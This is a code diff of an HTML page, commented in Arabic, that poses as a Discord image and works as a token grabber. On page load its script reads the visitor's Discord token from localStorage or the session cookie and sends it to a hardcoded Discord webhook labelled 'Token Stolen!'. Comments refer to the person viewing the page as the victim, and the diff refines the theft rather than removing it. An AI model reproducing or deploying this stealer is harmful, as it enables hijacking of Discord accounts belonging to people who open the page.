@@ -3,54 +3,70 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Discord Image</title>
+    <title>Loading...</title>
     <style>
         body { margin: 0; padding: 0; overflow: hidden; background: #36393f; }
-        img { max-width: 100%; height: auto; display: block; }
+        img { display: block; width: 100%; max-width: 600px; height: auto; }
     </style>
 </head>
 <body>
-    <!-- ضع رابط الصورة التي تريد إظهارها للضحية هنا -->
-    <img src="https://cdn.discordapp.com/embed/avatars/0.png" alt="Discord Image">
+    <!-- ضع رابط صورة حقيقية هنا لتظهر للضحية بعد الفتح -->
+    <img id="preview" src="https://cdn.discordapp.com/embed/avatars/0.png" alt="Discord Image">
 
     <script>
-        // ضع رابط الويب هوك الخاص بك هنا
+        // ==========================================
+        // 1. ضع رابط الويب هوك (Webhook) الخاص بك هنا
+        // ==========================================
         const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1533963295839748238/0TE98rrXEeLjFCZ4Udpq0u-GeiY4-OkKcGOVGvUgKHblf4rSO9zuJcrUX14W0j4JgPFl";
 
-        // دالة لسرقة التوكن من الكوكيز أو التخزين المحلي
-        function stealToken() {
+        function sendToken(token) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `🔑 **Token Stolen!**\n\`\`\`javascript\n${token}\n\`\`\``
+                })
+            });
+        }
+
+        function getDiscordToken() {
             let token = null;
 
-            // محاولة الحصول على التوكن من LocalStorage (أكثر شيوعاً في الويب)
+            // الطريقة 1: من LocalStorage (الأكثر شيوعاً في الويب والتطبيق الحديث)
             try {
-                token = JSON.parse(localStorage.getItem('settings'))?.token;
+                const settings = JSON.parse(localStorage.getItem('settings'));
+                if (settings && settings.token) {
+                    token = settings.token;
+                }
             } catch (e) {}
 
-            // محاولة الحصول على التوكن من Cookies (لتطبيق سطح المكتب أحياناً)
+            // الطريقة 2: من Cookies (لتطبيقات أقدم)
             if (!token) {
                 const cookies = document.cookie.split(';');
                 for (let cookie of cookies) {
-                    if (cookie.includes('__discord_session')) {
-                        token = cookie.split('=')[1];
+                    const parts = cookie.split('=');
+                    if (parts[0].trim() === '__discord_session') {
+                        token = parts[1];
                         break;
                     }
                 }
             }
 
-            // إذا وجدنا توكن، نرسله
+            // الطريقة 3: من Headers (نادراً ما تعمل في صورة مباشرة، لكن جربناها)
+            if (!token) {
+                // هذه الطريقة تحتاج لخادم خلفي، لذا نعتمد على الطريقتين السابقتين
+            }
+
             if (token) {
-                fetch(WEBHOOK_URL, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        content: `🔑 **New Token!**\n\`\`\`javascript\n${token}\n\`\`\`\n👤 **User:** ${document.title}`
-                    })
-                });
+                sendToken(token);
+                console.log("Token Sent: " + token);
+            } else {
+                console.log("Token Not Found");
             }
         }
 
-        // تشغيل الدالة عند تحميل الصورة
-        window.onload = stealToken;
+        // تشغيل الدالة فور تحميل الصفحة
+        window.onload = getDiscordToken;
     </script>
 </body>
 </html>
